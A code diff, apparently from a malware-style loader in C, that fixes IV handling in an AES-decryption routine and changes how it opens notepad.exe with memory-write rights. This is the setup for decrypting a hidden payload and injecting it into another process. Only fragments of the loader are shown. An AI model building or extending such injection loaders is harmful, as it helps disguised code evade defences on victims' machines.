@@ -51,6 +51,13 @@ BOOL AesDecryptor(IN PBYTE key, IN SIZE_T szKey, IN PBYTE iv, IN SIZE_T szIv, IN
 	BCRYPT_ALG_HANDLE hAlgHandle = NULL;
 	BCRYPT_KEY_HANDLE hKeyHandle = NULL;
 
+	BYTE tempIv[16] = { 0 };
+	for (size_t i = 0; i < szIv; i++)
+	{
+		tempIv[i] = iv[i];
+	}
+
+
 	// Open Handle to Alg Provider
 	status = BCryptOpenAlgorithmProvider(&hAlgHandle, BCRYPT_AES_ALGORITHM, NULL, 0);
 	if (!BCRYPT_SUCCESS(status)) {
@@ -92,7 +99,7 @@ BOOL AesDecryptor(IN PBYTE key, IN SIZE_T szKey, IN PBYTE iv, IN SIZE_T szIv, IN
 
 	// Get the length of the plain text ouput
 	ULONG cbPlainSize = 0;
-	status = BCryptDecrypt(hKeyHandle, buf, (ULONG)szBuf - 1, NULL, iv, (ULONG)szIv, NULL, 0, &cbPlainSize, BCRYPT_BLOCK_PADDING);
+	status = BCryptDecrypt(hKeyHandle, buf, (ULONG)szBuf - 1, NULL, tempIv, (ULONG)szIv, NULL, 0, &cbPlainSize, BCRYPT_BLOCK_PADDING);
 	if (!BCRYPT_SUCCESS(status)) {
 		printf("[!] Failed obtaining PlainSize,0x%08X\n", status);
 		HeapFree(GetProcessHeap(), 0, AllocMem);
@@ -169,7 +176,7 @@ int main() {
 
 	int pid = GetPidByName(L"notepad.exe");
 	
-	hProc = OpenProcess(PROCESS_ALL_ACCESS, FALSE, pid);
+	hProc = OpenProcess(PROCESS_VM_OPERATION | PROCESS_VM_WRITE, FALSE, pid);
 	if (hProc == NULL) {
 		printf("[!] Error opening process, %lu\n", GetLastError());
 		return -1;
